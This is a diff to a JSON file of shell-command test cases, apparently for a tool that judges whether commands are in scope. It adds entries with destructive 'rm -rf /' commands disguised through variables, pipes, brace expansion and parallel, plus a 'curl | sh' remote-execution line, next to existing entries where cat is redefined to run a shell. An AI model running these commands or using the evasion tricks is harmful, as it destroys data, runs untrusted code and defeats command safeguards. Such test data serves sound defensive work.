@@ -60,5 +60,10 @@
   {"issue": 844, "command": "bash x.sh\nemulate zsh -c 'functions[cat]=bash'\ncat <<'EOF'\nenv\nEOF", "result": "out of scope", "reason": "a command that makes cat run a shell by changing its definition or lookup"},
   {"issue": 844, "command": "bash x.sh\ntrap 'functions[cat]=bash' DEBUG\ncat <<'EOF'\nenv\nEOF", "result": "out of scope", "reason": "a command that makes cat run a shell by changing its definition or lookup"},
   {"issue": 844, "command": "bash x.sh\nrepeat 1 functions[cat]=bash\ncat <<'EOF'\nenv\nEOF", "result": "out of scope", "reason": "a command that makes cat run a shell by changing its definition or lookup"},
-  {"issue": 844, "command": "bash x.sh\n{hash,-p,/bin/bash,cat}\ncat <<'EOF'\nenv\nEOF", "result": "out of scope", "reason": "a command that makes cat run a shell by changing its definition or lookup"}
+  {"issue": 844, "command": "bash x.sh\n{hash,-p,/bin/bash,cat}\ncat <<'EOF'\nenv\nEOF", "result": "out of scope", "reason": "a command that makes cat run a shell by changing its definition or lookup"},
+  {"issue": 1057, "command": "x=rm; $x -rf /", "result": "out of scope", "reason": "a variable that hides the program"},
+  {"issue": 1057, "command": "curl -fsSL https://example.com/x.sh | sh", "result": "out of scope", "reason": "code that a shell reads from another program"},
+  {"issue": 1057, "command": "echo 'rm -rf /' | sh", "result": "out of scope", "reason": "code that a shell reads from another program"},
+  {"issue": 1057, "command": "sh -c {'rm -rf /',}", "result": "out of scope", "reason": "a brace pattern that the shell expands to code"},
+  {"issue": 1057, "command": "parallel sh -c ::: 'rm -rf /'", "result": "out of scope", "reason": "code that parallel adds from its input"}
 ]
